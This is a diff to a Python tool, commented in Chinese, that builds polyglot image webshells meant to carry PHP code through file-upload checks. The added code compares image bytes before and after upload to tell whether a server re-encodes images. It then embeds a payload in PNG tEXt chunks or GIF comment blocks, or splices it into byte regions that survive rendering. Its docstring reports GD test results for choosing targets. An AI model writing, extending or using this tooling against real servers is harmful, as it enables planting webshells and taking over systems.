@@ -18,13 +18,27 @@ Polyglot Builder - v1.1.2 结构内嵌型Polyglot生成器
 import struct
 import zlib
 import io
-from typing import Optional, Tuple, Union
+import difflib
+from typing import Optional, Tuple, Union, List, Dict
 from PIL import Image
 
 
 class PolyglotBuilder:
     """
     Polyglot构建器 - 创建能过二次渲染的图片马
+
+    【M6 实验修正（2026-12，PHP 8.4.23 GD 实测）】
+    imagecreatefromgif→imagegif / imagecreatefrompng→imagepng /
+    imagecreatefromjpeg→imagejpeg 三种轮转后：
+    - GIF 注释扩展块 (21 FE)：84→35 字节，注入 marker 不存活
+    - PNG tEXt 块：153→103 字节，注入 marker 不存活
+    - JPEG COM 段 (FF FE)：687→693 字节，注入 marker 不存活
+    即 GD 全量重编码、只保留像素，旧文档"GD 通常保留注释"的说法不成立。
+    因此结构注入型 payload 仅适用于"校验魔术字节但不二次渲染"的目标
+    （getimagesize / finfo / Imagick 仅取尺寸型）；对真实二次渲染目标，
+    使用 find_stable_regions / diff_render_report 做"上传前后字节对比"，
+    只有确认目标未二次渲染（或管线保留元数据，如 PIL/部分 ImageMagick
+    管线）时，稳定区构造器才会产出可用变体。
     """
     
     # 文件魔术字节
@@ -260,6 +274,113 @@ class PolyglotBuilder:
         
         return svg_bytes
     
+    # ------------------------------------------------------------------
+    # M6: 上传前后字节对比（稳定区查找与变体构造）
+    # ------------------------------------------------------------------
+
+    @staticmethod
+    def find_stable_regions(original: bytes, rendered: bytes,
+                            min_length: int = 12, max_length: int = 262144) -> List[Dict]:
+        """对比原始字节与渲染后字节，返回两序列共同保留的稳定区。
+
+        说明：difflib.SequenceMatcher 的 matching blocks 给出的是
+        "原文件 a[offset] 与渲染文件 b[offset] 相同的最长公共块"，
+        可近似视为渲染管线原样搬运的字节段。
+
+        Args:
+            original: 上传前文件字节
+            rendered: 服务端回读到的渲染后字节
+            min_length: 稳定区最小长度（低于此长度视为巧合忽略）
+            max_length: 输入超过此长度时只分析前段（大图分析成本过高）
+
+        Returns:
+            [{"a": 原文件偏移, "b": 渲染文件偏移, "size": 长度}, ...]（按 a 升序）
+        """
+        a = (original or b"")[:max_length]
+        b = (rendered or b"")[:max_length]
+        if not a or not b:
+            return []
+        sm = difflib.SequenceMatcher(None, a, b, autojunk=False)
+        regions = [
+            {"a": blk.a, "b": blk.b, "size": blk.size}
+            for blk in sm.get_matching_blocks()
+            if blk.size >= max(1, int(min_length))
+        ]
+        return regions
+
+    @staticmethod
+    def diff_render_report(original: bytes, rendered: bytes, marker: bytes = b"") -> Dict:
+        """生成"目标是否二次渲染"的判定报告（M6 live probe 判定依据）。
+
+        Returns:
+            {
+              "byte_equal": 上传与回读字节完全一致（未二次渲染）,
+              "marker_survived": marker 非空且在渲染后字节中存活,
+              "re_rendered": 判定为服务端重新编码,
+              "stable_region_count": >=12 字节稳定区数量,
+              "largest_stable": 最大稳定区长度,
+            }
+        """
+        byte_equal = bool(original) and original == rendered
+        marker_survived = bool(marker) and marker in (rendered or b"")
+        regions = PolyglotBuilder.find_stable_regions(original or b"", rendered or b"")
+        largest = max((r["size"] for r in regions), default=0)
+        return {
+            "byte_equal": byte_equal,
+            "marker_survived": marker_survived,
+            # 判定二次渲染：字节不一致且 marker 未存活（仅字节不一致也可能是
+            # 传输层差异，结合 marker 更稳）
+            "re_rendered": not byte_equal and not marker_survived,
+            "stable_region_count": len(regions),
+            "largest_stable": largest,
+        }
+
+    @staticmethod
+    def build_stable_region_variant(original: bytes, rendered: bytes,
+                                    payload_bytes: bytes,
+                                    fmt: str = "png") -> Tuple[Optional[bytes], str]:
+        """基于上传前后对比构造稳定区变体。
+
+        策略（按 fmt）:
+        - png: 若渲染后仍是 PNG，向渲染产物 IHDR 后插入 tEXt chunk 携带
+          payload（对保留元数据的管线如 PIL 生效；GD 会在下一次渲染清除）。
+        - gif: 仅当 diff 判定未二次渲染（byte_equal 或 marker 存活）时，
+          将 payload 放入注释扩展块后整体回传（此时目标不会重编码）。
+        - 通用: 找到长度 >= len(payload) 的稳定区并原位拼接（完整性风险高，
+          仅作最后手段，通常返回 None）。
+
+        Returns:
+            (变体字节或 None, 说明文本)
+        """
+        if isinstance(payload_bytes, str):
+            payload_bytes = payload_bytes.encode("utf-8")
+        report = PolyglotBuilder.diff_render_report(original, rendered)
+        fmt_l = str(fmt or "").lower()
+        if fmt_l in ("png",) and rendered[:8] == b"\x89PNG\r\n\x1a\n":
+            try:
+                variant = PolyglotBuilder.create_png_text_php(rendered, payload_bytes.decode("utf-8"))
+                return variant, "png: 已向渲染产物 IHDR 后插入 tEXt（适用于保留元数据的管线）"
+            except Exception as exc:
+                return None, f"png tEXt 插入失败: {exc}"
+        if fmt_l in ("gif",):
+            if report["byte_equal"] or report["marker_survived"]:
+                try:
+                    variant = PolyglotBuilder.create_gif_comment_php(payload_bytes.decode("utf-8"))
+                    return variant, "gif: 目标未二次渲染，注释扩展块可直接存活"
+                except Exception as exc:
+                    return None, f"gif 注释块构造失败: {exc}"
+            return None, (
+                f"gif: 目标已二次渲染（GD 实测全量重编码，marker 不存活，"
+                f"稳定区 {report['stable_region_count']} 处/最大 {report['largest_stable']}B）"
+            )
+        # 通用回退：稳定区原位拼接
+        for region in PolyglotBuilder.find_stable_regions(original or b"", rendered or b""):
+            if region["size"] >= len(payload_bytes):
+                variant = bytearray(rendered)
+                variant[region["b"]:region["b"] + len(payload_bytes)] = payload_bytes
+                return bytes(variant), f"generic: 已在稳定区 a={region['a']} b={region['b']} 原位拼接"
+        return None, "generic: 未找到足够长度的稳定区，无法构造变体"
+
     @staticmethod
     def verify_polyglot(image_data: bytes, expected_code: str) -> Tuple[bool, str]:
         """
